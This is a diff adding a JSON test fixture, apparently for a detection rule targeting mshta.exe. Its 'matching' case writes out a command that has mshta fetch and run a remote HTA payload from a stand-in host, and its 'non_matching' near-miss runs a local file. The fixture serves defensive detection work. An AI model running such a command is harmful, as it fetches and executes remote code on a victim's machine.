@@ -1,0 +1,11 @@
+{
+  "matching": {
+    "image": "C:\\Windows\\System32\\mshta.exe",
+    "cmdline": "mshta.exe http://10.0.0.1/payload.hta"
+  },
+  "non_matching": {
+    "image": "C:\\Windows\\System32\\mshta.exe",
+    "cmdline": "mshta.exe C:\\Users\\Public\\report.hta",
+    "note": "Near miss: mshta running a local HTA carries no URL scheme; the boundary is a remote http/https/ftp argument, not mshta itself."
+  }
+}
